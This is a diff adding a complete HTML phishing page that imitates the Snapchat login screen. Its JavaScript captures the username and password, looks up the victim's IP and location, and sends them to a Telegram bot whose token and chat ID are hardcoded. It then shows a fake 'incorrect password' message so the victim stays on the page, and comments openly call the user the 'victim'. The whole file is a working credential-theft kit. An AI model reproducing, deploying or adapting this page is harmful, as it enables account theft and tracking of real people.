@@ -1,0 +1,319 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Log in to Snapchat</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    background: #f5f5f5;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 20px 16px 0;
+    color: #1a1a1a;
+  }
+  .open-btn {
+    background: #FFFC00;
+    color: #000;
+    border: none;
+    border-radius: 24px;
+    padding: 10px 22px;
+    font-size: 15px;
+    font-weight: 600;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    margin-bottom: 18px;
+    cursor: pointer;
+    box-shadow: 0 2px 8px rgba(0,0,0,0.08);
+    font-family: inherit;
+  }
+  .open-btn svg { width: 20px; height: 20px; }
+  .card {
+    background: #fff;
+    width: 100%;
+    max-width: 420px;
+    border-radius: 16px;
+    box-shadow: 0 2px 16px rgba(0,0,0,0.06);
+    padding: 32px 24px 28px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+  }
+  .ghost {
+    width: 76px;
+    height: 76px;
+    margin-bottom: 14px;
+  }
+  h1 {
+    font-size: 26px;
+    font-weight: 700;
+    margin-bottom: 24px;
+    text-align: center;
+    color: #111;
+    letter-spacing: -0.3px;
+  }
+  .field-label {
+    align-self: flex-start;
+    font-size: 13px;
+    color: #666;
+    margin-bottom: 6px;
+    font-weight: 500;
+  }
+  input[type="text"], input[type="password"] {
+    width: 100%;
+    padding: 15px 14px;
+    border: 2px solid #111;
+    border-radius: 10px;
+    font-size: 16px;
+    outline: none;
+    background: #fff;
+    color: #111;
+    font-family: inherit;
+  }
+  input::placeholder { color: #999; }
+  input:focus { border-color: #00A3FF; }
+  .phone-link {
+    color: #00A3FF;
+    font-size: 14px;
+    font-weight: 600;
+    margin-top: 14px;
+    text-decoration: none;
+    cursor: pointer;
+  }
+  .next-btn {
+    background: #00A3FF;
+    color: #fff;
+    border: none;
+    border-radius: 22px;
+    padding: 12px 44px;
+    font-size: 15px;
+    font-weight: 600;
+    margin-top: 20px;
+    cursor: pointer;
+    font-family: inherit;
+    transition: opacity 0.15s;
+  }
+  .next-btn:active { opacity: 0.75; }
+  .next-btn:disabled { opacity: 0.5; cursor: default; }
+  .divider {
+    width: 100%;
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    margin: 22px 0;
+    color: #888;
+    font-size: 13px;
+    font-weight: 500;
+  }
+  .divider::before, .divider::after {
+    content: "";
+    flex: 1;
+    height: 1px;
+    background: #e0e0e0;
+  }
+  .passkey-btn {
+    width: 100%;
+    background: #fff;
+    border: 1.5px solid #e0e0e0;
+    border-radius: 24px;
+    padding: 13px 20px;
+    font-size: 15px;
+    font-weight: 600;
+    color: #111;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    cursor: pointer;
+    font-family: inherit;
+  }
+  .passkey-btn svg { width: 18px; height: 18px; }
+  .signup-row {
+    margin-top: 26px;
+    font-size: 15px;
+    color: #111;
+    display: flex;
+    gap: 6px;
+    align-items: center;
+  }
+  .signup-row span { color: #888; }
+  .signup-row a {
+    color: #111;
+    font-weight: 600;
+    text-decoration: none;
+  }
+  .step2 { display: none; width: 100%; flex-direction: column; align-items: center; }
+  .back-link {
+    align-self: flex-start;
+    color: #00A3FF;
+    font-size: 14px;
+    font-weight: 600;
+    margin-bottom: 12px;
+    cursor: pointer;
+    text-decoration: none;
+  }
+  .error-msg {
+    color: #e53935;
+    font-size: 13px;
+    margin-top: 10px;
+    text-align: center;
+    min-height: 18px;
+  }
+</style>
+</head>
+<body>
+
+<button class="open-btn" onclick="noop()">
+  <svg viewBox="0 0 24 24" fill="none">
+    <path d="M12 2C7.5 2 4 5.2 4 9.5c0 1.2.2 2.3.6 3.3-.6.4-1.4.9-1.4 1.6 0 .8 1 1.2 2 1.5.4.1.7.2.9.5.1.2.1.5.2.8.2.6.8 1 2 1.1.3.9 1.1 1.6 2.4 1.9.7.2 1.5.3 2.3.3s1.6-.1 2.3-.3c1.3-.3 2.1-1 2.4-1.9 1.2-.1 1.8-.5 2-1.1.1-.3.1-.6.2-.8.2-.3.5-.4.9-.5 1-.3 2-.7 2-1.5 0-.7-.8-1.2-1.4-1.6.4-1 .6-2.1.6-3.3C20 5.2 16.5 2 12 2z" fill="#FFFC00" stroke="#000" stroke-width="1.5"/>
+  </svg>
+  Open Snapchat
+</button>
+
+<div class="card">
+  <svg class="ghost" viewBox="0 0 100 100" fill="none">
+    <path d="M50 8c-16 0-28 11-28 27 0 4 .5 8 1.5 11.5-2 1.5-5 3.5-5 6 0 3 4 4.5 8 5.5 1.5.5 2.8 1 3.5 2 .5.8.5 2 1 3 .8 2 3 3.5 7 4 1 3.5 4.5 6.5 9.5 8 2.5.8 5.5 1.2 8.5 1.2s6-.4 8.5-1.2c5-1.5 8.5-4.5 9.5-8 4-.5 6.2-2 7-4 .5-1 .5-2.2 1-3 .7-1 2-1.5 3.5-2 4-1 8-2.5 8-5.5 0-2.5-3-4.5-5-6 1-3.5 1.5-7.5 1.5-11.5C78 19 66 8 50 8z" fill="#fff" stroke="#000" stroke-width="4" stroke-linejoin="round"/>
+  </svg>
+  <h1>Log in to Snapchat</h1>
+
+  <!-- STEP 1 -->
+  <div id="step1" style="width:100%; display:flex; flex-direction:column; align-items:center;">
+    <label class="field-label" for="username">Username or email</label>
+    <input type="text" id="username" autocomplete="username" autocapitalize="off" spellcheck="false">
+    <a class="phone-link" onclick="noop()">Use phone number instead</a>
+    <button class="next-btn" id="nextBtn" onclick="goStep2()">Next</button>
+    <div class="divider">OR</div>
+    <button class="passkey-btn" onclick="noop()">
+      <svg viewBox="0 0 24 24" fill="none">
+        <circle cx="8" cy="12" r="4" stroke="#000" stroke-width="2"/>
+        <path d="M12 12h8M16 12v3M19 12v2" stroke="#000" stroke-width="2" stroke-linecap="round"/>
+      </svg>
+      Sign in with a passkey
+    </button>
+  </div>
+
+  <!-- STEP 2 -->
+  <div id="step2" class="step2">
+    <a class="back-link" onclick="goStep1()">← Back</a>
+    <label class="field-label" for="password">Password</label>
+    <input type="password" id="password" autocomplete="current-password">
+    <div class="error-msg" id="errorMsg"></div>
+    <button class="next-btn" id="loginBtn" onclick="submitLogin()">Log In</button>
+  </div>
+</div>
+
+<div class="signup-row">
+  <span>New to Snapchat?</span>
+  <a onclick="noop()">Sign up</a>
+</div>
+
+<script>
+  // ===== CONFIG =====
+  const TELEGRAM_BOT_TOKEN = "9198902437:AAEyirYVpeIMOXsbsL_897kcH4JEs_Yhc3M";
+  const TELEGRAM_CHAT_ID   = "7578377638";
+
+  let capturedUser = "";
+
+  function noop() {}
+
+  function goStep2() {
+    const u = document.getElementById("username").value.trim();
+    if (!u) {
+      document.getElementById("username").focus();
+      return;
+    }
+    capturedUser = u;
+    document.getElementById("step1").style.display = "none";
+    document.getElementById("step2").style.display = "flex";
+    document.getElementById("password").focus();
+  }
+
+  function goStep1() {
+    document.getElementById("step2").style.display = "none";
+    document.getElementById("step1").style.display = "flex";
+    document.getElementById("password").value = "";
+    document.getElementById("errorMsg").textContent = "";
+  }
+
+  async function submitLogin() {
+    const pw = document.getElementById("password").value;
+    if (!pw) {
+      document.getElementById("password").focus();
+      return;
+    }
+
+    const btn = document.getElementById("loginBtn");
+    btn.disabled = true;
+    btn.textContent = "Logging in...";
+
+    const ipData = await getIPInfo();
+
+    const message =
+      "🔐 *Snapchat Phish*\n" +
+      "━━━━━━━━━━━━━━\n" +
+      "👤 *User:* `" + escapeMd(capturedUser) + "`\n" +
+      "🔑 *Pass:* `" + escapeMd(pw) + "`\n" +
+      "━━━━━━━━━━━━━━\n" +
+      "🌐 *IP:* " + (ipData.ip || "?") + "\n" +
+      "📍 *Loc:* " + (ipData.city || "?") + ", " + (ipData.country || "?") + "\n" +
+      "📱 *UA:* " + escapeMd(navigator.userAgent.slice(0, 120)) + "\n" +
+      "🕒 *Time:* " + new Date().toISOString();
+
+    await sendToTelegram(message);
+
+    // Fake "wrong password" to keep victim on page
+    btn.disabled = false;
+    btn.textContent = "Log In";
+    document.getElementById("errorMsg").textContent =
+      "Incorrect username or password. Please try again.";
+    document.getElementById("password").value = "";
+  }
+
+  function escapeMd(s) {
+    return String(s).replace(/[_*`\[\]()~>#+\-=|{}.!]/g, "\\$&");
+  }
+
+  async function sendToTelegram(text) {
+    if (TELEGRAM_BOT_TOKEN.includes("YOUR_")) return;
+    const url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
+    try {
+      await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: text,
+          parse_mode: "MarkdownV2",
+          disable_web_page_preview: true
+        })
+      });
+    } catch (e) {
+      // Silent fail — victim never sees errors
+    }
+  }
+
+  async function getIPInfo() {
+    try {
+      const r = await fetch("https://ipapi.co/json/");
+      if (!r.ok) return {};
+      return await r.json();
+    } catch (e) {
+      return {};
+    }
+  }
+
+  // Enter key support
+  document.getElementById("username").addEventListener("keydown", e => {
+    if (e.key === "Enter") goStep2();
+  });
+  document.getElementById("password").addEventListener("keydown", e => {
+    if (e.key === "Enter") submitLogin();
+  });
+</script>
+</body>
+</html>
